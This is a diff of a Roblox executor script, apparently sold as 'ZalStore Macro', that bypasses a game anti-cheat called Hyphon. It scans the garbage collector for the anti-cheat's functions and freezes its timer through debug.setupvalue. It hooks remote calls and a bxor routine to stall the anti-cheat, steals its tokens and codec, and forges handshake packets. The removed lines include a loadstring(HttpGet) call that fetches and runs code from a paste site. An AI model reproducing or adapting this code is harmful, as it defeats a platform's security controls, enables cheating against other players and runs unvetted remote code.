@@ -1,415 +1,250 @@
+--[[
+    ZalStore — Macro (zall.store)
+    Force Auto + No Recoil (FullScript gun mods, AutoFarm UI shell)
+]]
 
-    if LPH_OBFUSCATED == nil then
-        local assert = assert
-        local type = type
-        LPH_ENCNUM = function(toEncrypt, ...)
-            assert(type(toEncrypt) == "number" and #{...} == 0, "LPH_ENCNUM only accepts a single constant double or integer as an argument.")
-            return toEncrypt
-        end
-        LPH_NUMENC = LPH_ENCNUM
-        LPH_ENCSTR = function(toEncrypt, ...)
-            assert(type(toEncrypt) == "string" and #{...} == 0, "LPH_ENCSTR only accepts a single constant string as an argument.")
-            return toEncrypt
-        end
-        LPH_STRENC = LPH_ENCSTR
-        LPH_JIT = function(f, ...)
-            assert(type(f) == "function" and #{...} == 0, "LPH_JIT only accepts a single constant function as an argument.")
-            return f
-        end
-        LPH_JIT_MAX = LPH_JIT
-        LPH_NO_VIRTUALIZE = function(f, ...)
-            assert(type(f) == "function" and #{...} == 0, "LPH_NO_VIRTUALIZE only accepts a single constant function as an argument.")
-            return f
-        end
-        LRM_INIT_SCRIPT = function(f)
-            return f()
-        end
-        LPH_NO_UPVALUES = function(f, ...)
-            assert(type(f) == "function" and #{...} == 0, "LPH_NO_UPVALUES only accepts a single constant function as an argument.")
-            return f
-        end
-        LPH_CRASH = function(...)
-            assert(#{...} == 0, "LPH_CRASH does not accept any arguments.")
-        end
+if not LPH_OBFUSCATED then
+    LPH_NO_VIRTUALIZE = function(f)
+        return f
+    end
+    LPH_JIT = LPH_NO_VIRTUALIZE
+    LPH_JIT_MAX = LPH_NO_VIRTUALIZE
+end
+
+if getgenv().ZalStoreMacro then
+    return
+end
+getgenv().ZalStoreMacro = true
+
+do
+    task.wait(1)
+
+    if not game:IsLoaded() then
+        game.Loaded:Wait()
     end
 
-    pcall(function()
-        local coreGui = (gethui and gethui()) or (cloneref and cloneref(game:GetService("CoreGui")) or game:GetService("CoreGui"))
-        local old = coreGui:FindFirstChild("ZalStoreMacro")
-        if old then
-            old:Destroy()
+    local Players = game:GetService("Players")
+    local lp = Players.LocalPlayer or Players.PlayerAdded:Wait()
+    if not lp.Character then
+        lp.CharacterAdded:Wait()
+    end
+
+    if not getgenv().rejoined_and_farming then
+        local pg = lp:FindFirstChild("PlayerGui") or lp:WaitForChild("PlayerGui", 30)
+        if pg then
+            repeat
+                task.wait(0.1)
+            until pg:FindFirstChild("IntroUI") == nil
         end
-    end)
-    getgenv().ZalStoreMacro = true
-
-    do
-        task.wait(1)
-
-        if not game:IsLoaded() then
-            game.Loaded:Wait()
-        end
-
-        local Players = game:GetService("Players")
-        local lp = Players.LocalPlayer or Players.PlayerAdded:Wait()
-        if not lp.Character then 
-            lp.CharacterAdded:Wait()
-        end
-
-        if not getgenv().rejoined_and_farming then
-            local pg = lp:FindFirstChild("PlayerGui") or lp:WaitForChild("PlayerGui", 30)
-            if pg then
-                repeat
-                    task.wait(0.1)
-                until pg:FindFirstChild("IntroUI") == nil
-            end
-        else
-            task.wait(60)
+    else
+        task.wait(60)
+        pcall(function()
+            getconnections(lp.PlayerGui.IntroUI.SurfaceGui.Frame.Play.MouseButton1Click)[1]:Fire()
+        end)
+        local timeout = tick() + 15
+        while lp.PlayerGui:FindFirstChild("IntroUI") and tick() < timeout do
             pcall(function()
                 getconnections(lp.PlayerGui.IntroUI.SurfaceGui.Frame.Play.MouseButton1Click)[1]:Fire()
             end)
-            local timeout = tick() + 15
-            while lp.PlayerGui:FindFirstChild("IntroUI") and tick() < timeout do
-                pcall(function()
-                    getconnections(lp.PlayerGui.IntroUI.SurfaceGui.Frame.Play.MouseButton1Click)[1]:Fire()
-                end)
-                task.wait(0.25)
-            end
-            task.wait(10)
+            task.wait(0.25)
         end
-
-        if game.PlaceId ~= 15124180230 then
-            local RunService = game:GetService("RunService")
-            local hyphonSource
-            local function UnwrapFn(value)
-                if typeof(value) == "function" then
-                    return value
-                end
-                if type(value) == "table" then
-                    if typeof(value[1]) == "function" then
-                        return value[1]
-                    end
-                    for _, child in pairs(value) do
-                        if typeof(child) == "function" then
-                            return child
-                        end
-                    end
-                end
-            end
-            pcall(function()
-                local named = UnwrapFn(filtergc("function", { IgnoreExecutor = true, Name = "OWpCsbCTXfeDG" }, true))
-                if typeof(named) == "function" then
-                    hyphonSource = debug.info(named, "s")
-                end
-            end)
-            if not hyphonSource then
-                pcall(function()
-                    local fn2102 = UnwrapFn(filtergc("function", { StartLine = 2102, IgnoreExecutor = true }, true))
-                    if typeof(fn2102) == "function" then
-                        hyphonSource = debug.info(fn2102, "s")
-                    end
-                end)
-            end
-            local function FindTwentyMin(line)
-                if type(hyphonSource) ~= "string" then
-                    return nil
-                end
-                local ok, fn = pcall(function()
-                    return filtergc("function", {
-                        StartLine = line,
-                        Source = hyphonSource,
-                        IgnoreExecutor = true,
-                    }, true)
-                end)
-                if ok then
-                    return UnwrapFn(fn)
-                end
-            end
-            local TimerFn = FindTwentyMin(4262) or FindTwentyMin(4263)
-            if typeof(TimerFn) == "function" then
-                local uv4
-                pcall(function()
-                    uv4 = debug.getupvalue(TimerFn, 4)
-                end)
-                if type(uv4) == "number" or uv4 == nil then
-                    pcall(debug.setupvalue, TimerFn, 4, 0 / 0)
-                    task.spawn(function()
-                        while RunService.Stepped:Wait() do
-                            pcall(debug.setupvalue, TimerFn, 4, 0 / 0)
-                        end
-                    end)
-                end
-            end
-        end
-
-        task.wait()
+        task.wait(10)
     end
 
-
-    do
-        local genv = getgenv()
-        if game.PlaceId == 15124180230 then
-            genv.HyphonReady = true
-            shared.Emulation_Loaded = true
-        elseif not (genv.HyphonReady or shared.Emulation_Loaded) then
-            print("ZS | Emulating...")
-            local Emulate_Start = tick()
-            local pastefySuccess = false
+    if game.PlaceId ~= 15124180230 then
+        local RunService = game:GetService("RunService")
+        local hyphonSource
+        pcall(function()
+            local named = filtergc("function", { IgnoreExecutor = true, Name = "OWpCsbCTXfeDG" }, true)
+            if typeof(named) == "function" then
+                hyphonSource = debug.info(named, "s")
+            end
+        end)
+        if not hyphonSource then
             pcall(function()
-                pcall(function()
-                    local genvCompat = getgenv()
-                    if not genvCompat.__ZSPasteCompat then
-                        genvCompat.__ZSPasteCompat = true
-                        local function asFunction(value)
-                            if typeof(value) == "function" then
-                                return value
-                            end
-                            if type(value) ~= "table" then
-                                return nil
-                            end
-                            if typeof(value[1]) == "function" then
-                                return value[1]
-                            end
-                            for _, child in pairs(value) do
-                                if typeof(child) == "function" then
-                                    return child
-                                end
-                            end
-                            return nil
-                        end
-                        if typeof(filtergc) == "function" then
-                            local rawFiltergc = filtergc
-                            local function wrappedFiltergc(...)
-                                local wantOne = select(3, ...) == true
-                                local packed = table.pack(pcall(rawFiltergc, ...))
-                                if not packed[1] then
-                                    local kind, filter = ...
-                                    packed = table.pack(pcall(rawFiltergc, kind, filter))
-                                end
-                                if not packed[1] then
-                                    return nil
-                                end
-                                if wantOne then
-                                    for index = 2, packed.n do
-                                        local fn = asFunction(packed[index])
-                                        if fn then
-                                            return fn
-                                        end
-                                    end
-                                    return nil
-                                end
-                                return packed[2]
-                            end
-                            filtergc = wrappedFiltergc
-                            genvCompat.filtergc = wrappedFiltergc
-                        end
-                        if typeof(debug) == "table" then
-                            if typeof(debug.info) == "function" then
-                                local rawInfo = debug.info
-                                pcall(function()
-                                    debug.info = function(fn, ...)
-                                        if typeof(fn) ~= "function" then
-                                            local unwrapped = asFunction(fn)
-                                            if unwrapped then
-                                                fn = unwrapped
-                                            end
-                                        end
-                                        return rawInfo(fn, ...)
-                                    end
-                                end)
-                            end
-                            if typeof(debug.getupvalue) == "function" then
-                                local rawGetupvalue = debug.getupvalue
-                                pcall(function()
-                                    debug.getupvalue = function(fn, index)
-                                        if typeof(fn) ~= "function" then
-                                            local unwrapped = asFunction(fn)
-                                            if unwrapped then
-                                                fn = unwrapped
-                                            end
-                                        end
-                                        return rawGetupvalue(fn, index)
-                                    end
-                                end)
-                            end
-                        end
-                    end
-                    loadstring(game:HttpGet("https://pastefy.app/yXiVEzTW/raw"))()
-                    repeat
-                        task.wait()
-                    until HyphonReady == true or getgenv().HyphonReady == true
-                end)
-
-                if HyphonReady == true or getgenv().HyphonReady == true then
-                    pastefySuccess = true
+                local fn2102 = filtergc("function", { StartLine = 2102, IgnoreExecutor = true }, true)
+                if typeof(fn2102) == "function" then
+                    hyphonSource = debug.info(fn2102, "s")
                 end
             end)
-
-            if not (genv.HyphonReady or shared.Emulation_Loaded) then
-
-            local cloneref = cloneref or function(x)
-                return x
+        end
+        local function FindTwentyMin(line)
+            if type(hyphonSource) ~= "string" then
+                return nil
             end
-            local Players = cloneref(game:GetService("Players"))
-            local Workspace = cloneref(game:GetService("Workspace"))
-            local MemoryStore = cloneref(game:GetService("MemoryStoreService"))
-            local LocalPlayer = Players.LocalPlayer or Players.PlayerAdded:Wait()
+            local ok, fn = pcall(function()
+                return filtergc("function", {
+                    StartLine = line,
+                    Source = hyphonSource,
+                    IgnoreExecutor = true,
+                }, true)
+            end)
+            if ok and typeof(fn) == "function" then
+                return fn
+            end
+        end
+        local TimerFn = FindTwentyMin(4262) or FindTwentyMin(4263)
+        if typeof(TimerFn) == "function" then
+            local uv4
+            pcall(function()
+                uv4 = debug.getupvalue(TimerFn, 4)
+            end)
+            if type(uv4) == "number" or uv4 == nil then
+                pcall(debug.setupvalue, TimerFn, 4, 0 / 0)
+                task.spawn(function()
+                    while RunService.Stepped:Wait() do
+                        pcall(debug.setupvalue, TimerFn, 4, 0 / 0)
+                    end
+                end)
+            end
+        end
+    end
 
-            local function Wrap(fn)
-                if typeof(newcclosure) ~= "function" then
+    task.wait()
+end
+
+do
+    local genv = getgenv()
+    if game.PlaceId == 15124180230 then
+        genv.HyphonReady = true
+        shared.Emulation_Loaded = true
+    elseif not (genv.HyphonReady or shared.Emulation_Loaded) then
+        print("ZS | Emulating...")
+        local Emulate_Start = tick()
+
+        local cloneref = cloneref or function(x)
+            return x
+        end
+        local Players = cloneref(game:GetService("Players"))
+        local Workspace = cloneref(game:GetService("Workspace"))
+        local MemoryStore = cloneref(game:GetService("MemoryStoreService"))
+        local ReplicatedStorage = cloneref(game:GetService("ReplicatedStorage"))
+        local LocalPlayer = Players.LocalPlayer or Players.PlayerAdded:Wait()
+
+        local function Wrap(fn)
+            if typeof(newcclosure) ~= "function" then
+                return fn
+            end
+            local ok, wrapped = pcall(newcclosure, fn)
+            return (ok and wrapped) or fn
+        end
+
+        local function AsFn(value)
+            if typeof(value) == "function" then
+                return value
+            end
+            if type(value) ~= "table" then
+                return nil
+            end
+            for _, child in pairs(value) do
+                if typeof(child) == "function" then
+                    return child
+                end
+            end
+        end
+
+        local function FindFn(filter, single)
+            if typeof(filtergc) ~= "function" then
+                return nil
+            end
+            local ok, result = pcall(filtergc, "function", filter, single ~= false)
+            if ok then
+                local fn = AsFn(result)
+                if fn then
                     return fn
                 end
-                local ok, wrapped = pcall(newcclosure, fn)
-                return (ok and wrapped) or fn
             end
-
-            -- Delta-safe: filtergc often returns a table of matches
-            local function AsFn(value)
-                if typeof(value) == "function" then
-                    return value
-                end
-                if type(value) ~= "table" then
-                    return nil
-                end
-                if typeof(value[1]) == "function" then
-                    return value[1]
-                end
-                for _, child in pairs(value) do
-                    if typeof(child) == "function" then
-                        return child
-                    end
-                end
+            ok, result = pcall(filtergc, "function", filter)
+            if ok then
+                return AsFn(result)
             end
+        end
 
-            local function FilterGc(filter, single)
-                if typeof(filtergc) ~= "function" then
-                    return nil
-                end
-                local ok, result
-                if single ~= false then
-                    ok, result = pcall(filtergc, "function", filter, true)
-                    if ok then
-                        local fn = AsFn(result)
-                        if fn then
-                            return fn
-                        end
-                    end
-                end
-                ok, result = pcall(filtergc, "function", filter)
-                if not ok then
-                    return nil
-                end
-                return result
+        local function FindAll(filter)
+            if typeof(filtergc) ~= "function" then
+                return {}
             end
-
-            local function IterFns(value)
-                local out = {}
-                if typeof(value) == "function" then
-                    out[1] = value
-                    return out
-                end
-                if type(value) ~= "table" then
-                    return out
-                end
-                for _, child in pairs(value) do
-                    if typeof(child) == "function" then
-                        out[#out + 1] = child
-                    end
-                end
-                return out
+            local ok, result = pcall(filtergc, "function", filter)
+            if not ok or result == nil then
+                return {}
             end
+            if typeof(result) == "function" then
+                return { result }
+            end
+            if type(result) ~= "table" then
+                return {}
+            end
+            return result
+        end
 
-            local function Uv(fn, index)
-                fn = AsFn(fn)
-                if typeof(fn) ~= "function" or type(index) ~= "number" then
-                    return nil
-                end
-                local ok, value = pcall(debug.getupvalue, fn, index)
-                if ok then
-                    return value
+        local function Uv(fn, index)
+            if typeof(fn) ~= "function" then
+                return nil
+            end
+            local ok, value = pcall(debug.getupvalue, fn, index)
+            if ok then
+                return value
+            end
+        end
+
+        local function FindScript()
+            if typeof(getnilinstances) ~= "function" then
+                return nil
+            end
+            for _, object in pairs(getnilinstances()) do
+                if object:IsA("Script") and #object.Name == 32 then
+                    return object
                 end
             end
+        end
 
-            local function FindHyphonScript()
-                if typeof(getnilinstances) ~= "function" then
-                    return nil
-                end
-                local ok, list = pcall(getnilinstances)
-                if not ok or type(list) ~= "table" then
-                    return nil
-                end
-                for _, object in pairs(list) do
-                    if typeof(object) == "Instance" and object:IsA("Script") and #object.Name == 32 then
-                        return object
-                    end
+        local function Remaining(last, interval)
+            last = tonumber(last)
+            if not last then
+                return 0
+            end
+            return math.max(0, interval - (tick() - last))
+        end
+
+        local Named
+        local deadline = tick() + 25
+        repeat
+            Named = FindFn({ IgnoreExecutor = true, Name = "OWpCsbCTXfeDG" }, true)
+            if typeof(Named) == "function" then
+                break
+            end
+            task.wait(0.1)
+        until tick() >= deadline
+
+        if typeof(Named) ~= "function" then
+            LocalPlayer:Kick("Emulator - engine not found!")
+            task.wait(9e9)
+        else
+            local Source = debug.info(Named, "s")
+            local Fn2247 = FindFn({ StartLine = 2247, Source = Source, IgnoreExecutor = true }, true)
+            local V5 = FindFn({ StartLine = 2823, Source = Source, IgnoreExecutor = true }, true)
+                or FindFn({ StartLine = 2846, Source = Source, IgnoreExecutor = true }, true)
+            local Fn2102 = FindFn({ StartLine = 2102, Source = Source, IgnoreExecutor = true }, true)
+                or FindFn({ StartLine = 2102, IgnoreExecutor = true }, true)
+
+            local FakeDec
+            if typeof(getfenv) == "function" then
+                local ok, env = pcall(getfenv, Named)
+                if ok and type(env) == "table" and typeof(env.fake_dec) == "function" then
+                    FakeDec = env.fake_dec
                 end
             end
+            if typeof(FakeDec) ~= "function" then
+                FakeDec = FindFn({ StartLine = 1097, Source = Source, IgnoreExecutor = true }, true)
+            end
 
-            -- Method from South Bronx Emulated.lua (works on Delta):
-            -- wait until Hyphon script / engine exists, hook remotes first, then resolve.
-            local Hyphon_Script
-            local OWpCsbCTXfeDG
-            local waitUntil = tick() + 60
-            repeat
-                Hyphon_Script = FindHyphonScript()
-                OWpCsbCTXfeDG = AsFn(FilterGc({ IgnoreExecutor = true, Name = "OWpCsbCTXfeDG" }, true))
-                if typeof(OWpCsbCTXfeDG) ~= "function" then
-                    OWpCsbCTXfeDG = AsFn(FilterGc({ StartLine = 2102, IgnoreExecutor = true }, true))
-                end
-                -- Only proceed once the engine fn exists (script alone is not enough on Delta)
-                if typeof(OWpCsbCTXfeDG) == "function" then
-                    break
-                end
-                task.wait(0.15)
-            until tick() >= waitUntil
-
-            if typeof(OWpCsbCTXfeDG) ~= "function" then
-                warn("ZS | Emulator - engine not found, continuing without Hyphon hooks")
+            if typeof(Fn2247) ~= "function" or typeof(Fn2102) ~= "function" then
+                LocalPlayer:Kick("Emulator - engine not found!")
+                task.wait(9e9)
             else
-                local Source = debug.info(OWpCsbCTXfeDG, "s")
-                local Function_2247 = AsFn(FilterGc({ StartLine = 2247, Source = Source, IgnoreExecutor = true }, true))
-                local V5_Function = AsFn(FilterGc({ StartLine = 2823, Source = Source, IgnoreExecutor = true }, true))
-                    or AsFn(FilterGc({ StartLine = 2846, Source = Source, IgnoreExecutor = true }, true))
-
-                if typeof(Function_2247) ~= "function" then
-                    warn("ZS | Emulator - engine not found, continuing without Hyphon hooks")
-                else
-                    local Last_RemoteFunction_Call
-                    local Last_Hyphon_Check
-                    local Captured_TokenTwo
-                    local Captured_Packet
-
-                    do
-                        local oldInvoke
-                        oldInvoke = hookfunction(Instance.new("RemoteFunction").InvokeServer, Wrap(function(self, ...)
-                            if typeof(self) == "Instance" and #self.Name == 3 then
-                                Last_RemoteFunction_Call = tick()
-                                local packet = ...
-                                if type(packet) == "table" then
-                                    Captured_Packet = packet
-                                    if packet[2] ~= nil then
-                                        Captured_TokenTwo = packet[2]
-                                    end
-                                end
-                            end
-                            return oldInvoke(self, ...)
-                        end))
-
-                        local oldFire
-                        oldFire = hookfunction(Instance.new("RemoteEvent").FireServer, Wrap(function(self, ...)
-                            if typeof(self) == "Instance" and self.Name == "Hyphon_Check" then
-                                Last_Hyphon_Check = tick()
-                            end
-                            return oldFire(self, ...)
-                        end))
-
-                        local captureUntil = tick() + 45
-                        repeat
-                            task.wait()
-                        until (Last_RemoteFunction_Call and Last_Hyphon_Check) or tick() >= captureUntil
-                    end
-
-                    local Encode
-                    for _, fn in pairs(IterFns(FilterGc({ Source = Source, StartLine = 2022 }, false))) do
+                local Encode
+                for _, fn in pairs(FindAll({ Source = Source, StartLine = 2022 })) do
+                    if typeof(fn) == "function" then
                         local probe = clonefunction and clonefunction(fn) or fn
                         local ok, result = pcall(probe, "a")
                         if ok and type(result) == "string" and string.find(result, "++", 1, true) then
@@ -417,194 +252,283 @@
                             break
                         end
                     end
+                end
+                if typeof(Encode) ~= "function" then
+                    Encode = Uv(Fn2102, 1)
+                end
 
-                    local Decode
-                    for _, fn in pairs(IterFns(FilterGc({ Source = Source, StartLine = 2054 }, false))) do
+                local Decode
+                for _, fn in pairs(FindAll({ Source = Source, StartLine = 2054 })) do
+                    if typeof(fn) == "function" then
                         local ok, result = pcall(fn, "^Vh#D(*kj#92=++ProtectedByHyphon")
                         if ok and result == "a" then
                             Decode = fn
                             break
                         end
                     end
+                end
+                if typeof(Decode) ~= "function" then
+                    Decode = Uv(Fn2102, 21)
+                end
 
-                    local FakeDec
-                    if typeof(getfenv) == "function" then
-                        local ok, env = pcall(getfenv, OWpCsbCTXfeDG)
-                        if ok and type(env) == "table" and typeof(env.fake_dec) == "function" then
-                            FakeDec = env.fake_dec
-                        end
-                    end
-                    if typeof(FakeDec) ~= "function" then
-                        FakeDec = AsFn(FilterGc({ StartLine = 1097, Source = Source, IgnoreExecutor = true }, true))
-                    end
+                if typeof(Encode) ~= "function" or typeof(Decode) ~= "function" or typeof(FakeDec) ~= "function" then
+                    LocalPlayer:Kick("Emulator - engine not found!")
+                    task.wait(9e9)
+                else
+                    genv.Hyphon_2102 = Fn2102
+                    genv.Hyphon_2247 = Fn2247
+                    genv.Hyphon_2846 = V5
+                    genv.Hyphon_fake_dec = FakeDec
+                    genv.Hyphon_Encode = Encode
+                    genv.Hyphon_Decode = Decode
+                    genv.Hyphon_Script = FindScript()
 
-                    local Fn2102 = AsFn(FilterGc({ StartLine = 2102, Source = Source, IgnoreExecutor = true }, true))
-                        or AsFn(FilterGc({ StartLine = 2102, IgnoreExecutor = true }, true))
-                    if typeof(Fn2102) ~= "function" then
-                        local line
-                        pcall(function()
-                            line = debug.info(OWpCsbCTXfeDG, "l")
-                        end)
-                        if line == 2102 then
-                            Fn2102 = OWpCsbCTXfeDG
-                        end
+                    local Remote = Uv(Fn2247, 2)
+                    if typeof(Remote) ~= "Instance" then
+                        Remote = Uv(Fn2247, 6)
                     end
-
-                    if typeof(Encode) ~= "function" then
-                        Encode = Uv(Fn2102, 1)
-                    end
-                    if typeof(Decode) ~= "function" then
-                        Decode = Uv(Fn2102, 21)
-                    end
-
-                    if typeof(Encode) ~= "function" or typeof(Decode) ~= "function" or typeof(FakeDec) ~= "function" or typeof(Fn2102) ~= "function" then
-                        warn("ZS | Emulator - Codec/FakeDec not found, continuing without Hyphon hooks")
-                    else
-                        local Remote = Uv(Function_2247, 2)
-                        if typeof(Remote) ~= "Instance" then
-                            Remote = Uv(Function_2247, 6)
-                        end
-                        if typeof(Remote) ~= "Instance" then
-                            local ReplicatedStorage = cloneref(game:GetService("ReplicatedStorage"))
-                            for _, folder in ipairs(ReplicatedStorage:GetChildren()) do
-                                if folder:IsA("Folder") and #folder.Name <= 4 then
-                                    local rf = folder:FindFirstChildOfClass("RemoteFunction")
-                                    if rf and #rf.Name <= 4 then
-                                        Remote = rf
-                                        break
-                                    end
+                    if typeof(Remote) ~= "Instance" then
+                        for _, folder in ipairs(ReplicatedStorage:GetChildren()) do
+                            if folder:IsA("Folder") and #folder.Name <= 4 then
+                                local rf = folder:FindFirstChildOfClass("RemoteFunction")
+                                if rf and #rf.Name <= 4 then
+                                    Remote = rf
+                                    break
                                 end
                             end
                         end
+                    end
 
-                        Hyphon_Script = Hyphon_Script or FindHyphonScript()
-                        local Hyphon_Check = MemoryStore:FindFirstChild("Hyphon_Check")
+                    local HyphonCheck = MemoryStore:FindFirstChild("Hyphon_Check")
+                    local Handshake = tostring(Uv(V5, 42) or Uv(V5, 5) or "V5")
+                    if Handshake == "" or #Handshake > 8 then
+                        Handshake = "V5"
+                    end
 
-                        local Handshake = tostring(Uv(V5_Function, 42) or Uv(V5_Function, 5) or "V5")
-                        if Handshake == "" or #Handshake > 8 then
-                            Handshake = "V5"
+                    local function Copy(value, seen)
+                        if type(value) ~= "table" then
+                            return value
                         end
+                        seen = seen or {}
+                        if seen[value] then
+                            return seen[value]
+                        end
+                        local out = {}
+                        seen[value] = out
+                        for key, child in pairs(value) do
+                            out[Copy(key, seen)] = Copy(child, seen)
+                        end
+                        return out
+                    end
 
-                        local Tablets = { tick(), tick(), tick(), tick(), tick(), tick() }
-                        pcall(function()
-                            for index, value in pairs(debug.getupvalues(Function_2247)) do
-                                if index >= 24 and index <= 29 and type(value) == "number" then
-                                    Tablets[index - 23] = value
-                                end
+                    local Data = {
+                        Template = nil,
+                        CheckVersion = nil,
+                        TokenOne = Uv(Fn2247, 3),
+                        TokenTwo = Uv(Fn2247, 4),
+                        Sixth = Uv(Fn2247, 16),
+                        FlagFive = "Hooks detected: _1__index",
+                        FlagSeven = "Hooked",
+                        TokenFour = Uv(Fn2247, 22),
+                        CurrentNumber = Uv(Fn2247, 7) or "0",
+                        Tenth = nil,
+                        SSL = 192429429429 - game.PlaceVersion / LocalPlayer.UserId + game.PlaceVersion,
+                        LuaFunction = nil,
+                        MetaCode = nil,
+                        Tablets = { tick(), tick(), tick(), tick(), tick(), tick() },
+                        LastRemote = nil,
+                        LastCheck = nil,
+                    }
+
+                    do
+                        local uv20 = Uv(Fn2247, 20)
+                        local uv21 = Uv(Fn2247, 21)
+                        if typeof(uv20) == "userdata" and uv21 ~= nil then
+                            local ok, tenth = pcall(function()
+                                return uv20[uv21]
+                            end)
+                            if ok then
+                                Data.Tenth = tenth
                             end
-                        end)
-
-                        local function GetTablets()
-                            return {
-                                Tablets[1],
-                                Tablets[2],
-                                Tablets[3],
-                                Tablets[4],
-                                Tablets[5],
-                                Tablets[6],
-                            }
                         end
+                    end
 
-                        local Data = {
-                            TokenOne = Uv(Function_2247, 3),
-                            TokenTwo = Captured_TokenTwo or Uv(Function_2247, 4),
-                            Sixth = Uv(Function_2247, 16),
-                            TokenFour = Uv(Function_2247, 22),
-                            CurrentNumber = Uv(Function_2247, 7) or "0",
-                            Tenth = nil,
-                            SSL = 192429429429 - game.PlaceVersion / LocalPlayer.UserId + game.PlaceVersion,
-                            CheckVersion = Handshake .. "Handshake_V5",
+                    pcall(function()
+                        for index, value in pairs(debug.getupvalues(Fn2247)) do
+                            if index >= 24 and index <= 29 and type(value) == "number" then
+                                Data.Tablets[index - 23] = value
+                            end
+                        end
+                    end)
+
+                    local function CopyTablets()
+                        return {
+                            Data.Tablets[1],
+                            Data.Tablets[2],
+                            Data.Tablets[3],
+                            Data.Tablets[4],
+                            Data.Tablets[5],
+                            Data.Tablets[6],
                         }
-
-                        do
-                            local uv20 = Uv(Function_2247, 20)
-                            local uv21 = Uv(Function_2247, 21)
-                            if typeof(uv20) == "userdata" and uv21 ~= nil then
-                                local ok, tenth = pcall(function()
-                                    return uv20[uv21]
-                                end)
-                                if ok then
-                                    Data.Tenth = tenth
-                                end
-                            end
-                        end
-
-                        if type(Captured_Packet) == "table" then
-                            if Captured_Packet[1] ~= nil then
-                                Data.TokenOne = Captured_Packet[1]
-                            end
-                            if Captured_Packet[4] ~= nil then
-                                local ok, decoded = pcall(Decode, Captured_Packet[4])
-                                if ok and decoded ~= nil then
-                                    Data.CurrentNumber = decoded
-                                end
-                            end
-                            if Captured_Packet[6] ~= nil then
-                                Data.Sixth = Captured_Packet[6]
-                            end
-                            if Captured_Packet[11] ~= nil then
-                                Data.TokenFour = Captured_Packet[11]
-                            end
-                            if type(Captured_Packet[12]) == "table" and type(Captured_Packet[12].Tablets) == "table" then
-                                for i = 1, 6 do
-                                    if type(Captured_Packet[12].Tablets[i]) == "number" then
-                                        Tablets[i] = Captured_Packet[12].Tablets[i]
-                                    end
-                                end
-                            end
-                            if type(Captured_Packet[13]) == "table" and Captured_Packet[13].SSL ~= nil then
-                                Data.SSL = Captured_Packet[13].SSL
-                            end
-                        end
-
-                        pcall(function()
-                            loadstring([[
-            local script32
-            if typeof(getnilinstances) == "function" then
-                for _, object in pairs(getnilinstances()) do
-                    if object:IsA("Script") and #object.Name == 32 then
-                        script32 = object
-                        break
                     end
-                end
-            end
-            if not script32 then
-                return
-            end
-            local old
-            old = hookfunction(bit32.bxor, function(...)
-                if not checkcaller() and getcallingscript() == script32 then
-                    return task.wait(9e9)
-                end
-                return old(...)
-            end)
-                            ]])()
-                        end)
 
+                    local function CapturePacket(packet)
+                        if type(packet) ~= "table" or packet[1] == nil then
+                            return
+                        end
+                        Data.Template = Copy(packet)
+                        Data.TokenOne = packet[1]
+                        if packet[2] ~= nil then
+                            Data.TokenTwo = packet[2]
+                        end
+                        if packet[4] ~= nil then
+                            local ok, decoded = pcall(Decode, packet[4])
+                            if ok and decoded ~= nil then
+                                Data.CurrentNumber = decoded
+                            end
+                        end
+                        if packet[5] ~= nil then
+                            Data.FlagFive = packet[5]
+                        end
+                        if packet[6] ~= nil then
+                            Data.Sixth = packet[6]
+                        end
+                        if packet[7] ~= nil then
+                            Data.FlagSeven = packet[7]
+                        end
+                        if packet[10] ~= nil then
+                            Data.Tenth = packet[10]
+                        end
+                        if packet[11] ~= nil then
+                            Data.TokenFour = packet[11]
+                        end
+                        if type(packet[12]) == "table" and type(packet[12].Tablets) == "table" then
+                            for i = 1, 6 do
+                                if type(packet[12].Tablets[i]) == "number" then
+                                    Data.Tablets[i] = packet[12].Tablets[i]
+                                end
+                            end
+                        end
+                        if type(packet[13]) == "table" then
+                            if packet[13].SSL ~= nil then
+                                Data.SSL = packet[13].SSL
+                            end
+                            if packet[13].LuaFunction ~= nil then
+                                Data.LuaFunction = packet[13].LuaFunction
+                            end
+                            if packet[13]["Metatable code"] ~= nil then
+                                Data.MetaCode = packet[13]["Metatable code"]
+                            end
+                        end
+                    end
+
+                    local function NextNumber()
+                        local current = Data.CurrentNumber
+                        local asNumber = tonumber(current)
+                        if asNumber then
+                            Data.CurrentNumber = tostring((asNumber + 1) % 3)
+                            return Data.CurrentNumber
+                        end
+                        local text = tostring(current or "0")
+                        if text == "0" then
+                            Data.CurrentNumber = "1"
+                        elseif text == "1" then
+                            Data.CurrentNumber = "2"
+                        else
+                            Data.CurrentNumber = "0"
+                        end
+                        return Data.CurrentNumber
+                    end
+
+                    local function BuildPacket()
+                        if type(Data.Template) == "table" then
+                            local packet = Copy(Data.Template)
+                            packet[1] = Data.TokenOne
+                            packet[2] = Data.TokenTwo
+                            packet[4] = Encode(tostring(NextNumber()))
+                            if Data.FlagFive ~= nil then
+                                packet[5] = Data.FlagFive
+                            end
+                            if Data.Sixth ~= nil then
+                                packet[6] = Data.Sixth
+                            end
+                            if Data.FlagSeven ~= nil then
+                                packet[7] = Data.FlagSeven
+                            end
+                            packet[8] = Encode(tostring(os.time()))
+                            packet[9] = tick()
+                            if Data.Tenth ~= nil then
+                                packet[10] = Copy(Data.Tenth)
+                            end
+                            packet[11] = Data.TokenFour
+                            packet[12] = packet[12] or {}
+                            packet[12].CurrentTick = Encode(tostring(tick()))
+                            packet[12].Tablets = CopyTablets()
+                            packet[13] = packet[13] or {}
+                            packet[13]["Metatable code"] = Data.MetaCode or Encode("nil")
+                            if Data.SSL ~= nil then
+                                packet[13].SSL = Data.SSL
+                            end
+                            if Data.LuaFunction ~= nil then
+                                packet[13].LuaFunction = Data.LuaFunction
+                            end
+                            return packet
+                        end
+
+                        if Data.TokenOne == nil or type(Data.TokenTwo) ~= "string" then
+                            return nil
+                        end
+
+                        local scriptName = (genv.Hyphon_Script and genv.Hyphon_Script.Name) or ""
+                        return {
+                            Data.TokenOne,
+                            Data.TokenTwo,
+                            [4] = Encode(tostring(NextNumber())),
+                            [5] = Data.FlagFive,
+                            [6] = Data.Sixth,
+                            [7] = Data.FlagSeven,
+                            [8] = Encode(tostring(os.time())),
+                            [9] = tick(),
+                            [10] = Data.Tenth,
+                            [11] = Data.TokenFour,
+                            [12] = {
+                                CurrentTick = Encode(tostring(tick())),
+                                Tablets = CopyTablets(),
+                            },
+                            [13] = {
+                                ["Metatable code"] = Data.MetaCode or Encode("nil"),
+                                SSL = Data.SSL,
+                                LuaFunction = Data.LuaFunction or {
+                                    true,
+                                    function() end,
+                                    string.format("Players.%s.PlayerGui.%s", LocalPlayer.Name, scriptName),
+                                    2283,
+                                    "",
+                                    0,
+                                    true,
+                                },
+                            },
+                        }
+                    end
+
